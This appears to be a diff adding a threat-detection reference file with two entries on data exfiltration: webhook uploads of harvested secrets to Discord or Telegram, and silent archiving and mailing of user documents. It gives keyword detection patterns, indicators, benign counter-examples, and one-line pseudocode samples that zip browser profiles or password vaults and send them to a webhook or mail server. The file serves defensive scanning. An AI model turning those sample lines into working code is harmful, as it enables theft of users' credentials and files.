@@ -1,0 +1,30 @@
+# ByteLab Threat Reference Module: Data Exfiltration Chains
+# Inert documentation, behavioral indicators, pseudocode, and benign disambiguation.
+
+[ENTRY]
+ID=EXFIL-001
+TITLE=Webhook Exfiltration of Harvested Secrets or Private Files
+CATEGORY=DATA_EXFILTRATION
+DEFAULT_SEVERITY=CRITICAL
+KEYWORDS=discord.com/api/webhooks,discordapp.com/api/webhooks,api.telegram.org/bot,sendDocument,MultipartFormDataContent,HttpClient.PostAsync,WebClient.UploadFile
+DESCRIPTION=Packages harvested local files, credentials, tokens, or user documents into multipart uploads or JSON payloads directed at chat webhooks (Discord/Telegram).
+INDICATORS=Sensitive local source (credentials, cookies, tokens, keystrokes, private user directories) linked via data flow to a webhook POST sink.
+MALICIOUS_EXAMPLE=var zip = ZipDirectory(browserProfiles); await http.PostAsync("https://discord.com/api/webhooks/123/abc", new ByteArrayContent(zip)); // Inert pseudocode
+BENIGN_EXAMPLE=await http.PostAsync(crashWebhookUrl, JsonContent.Create(new { appVersion = "1.0", trace = sanitizedStackTrace })); // Ordinary crash log telemetry
+LEGITIMATE_EXPLANATIONS=Developer crash reporters, user-approved feedback forms, or community bot status notifications transmitting non-sensitive logs.
+RECOMMENDATION=Always inspect upstream sources feeding the webhook call; flag as Critical only when sensitive secrets/PII flow into the payload.
+[/ENTRY]
+
+[ENTRY]
+ID=EXFIL-002
+TITLE=Staged Archive Compression & Silent Background Upload
+CATEGORY=DATA_EXFILTRATION
+DEFAULT_SEVERITY=HIGH
+KEYWORDS=ZipOutputStream,ZipFile.CreateFromDirectory,Environment.GetFolderPath,SpecialFolder.Desktop,SpecialFolder.MyDocuments,FtpWebRequest,SmtpClient
+DESCRIPTION=Enumerates Desktop, Documents, or external storage directories filtering by document extensions (`.txt`, `.pdf`, `.kdbx`, `.wallet`), archives them to temp storage, and uploads silently.
+INDICATORS=Directory walk over user document paths + temporary ZIP creation + SMTP/FTP/HTTP upload without user file-picker selection.
+MALICIOUS_EXAMPLE=foreach (var f in SearchFiles(docsDir, "*.kdbx")) archive.Add(f); smtpClient.Send(msgWithAttachment); // Inert pseudocode
+BENIGN_EXAMPLE=User-triggered project export (e.g. ByteLab Export ZIP) saving only to user-selected SAF destination URI.
+LEGITIMATE_EXPLANATIONS=User-initiated backup utilities or IDE project exporters writing to user-selected destinations.
+RECOMMENDATION=Verify whether directory traversal is user-authorized and inspect destination upload endpoints.
+[/ENTRY]
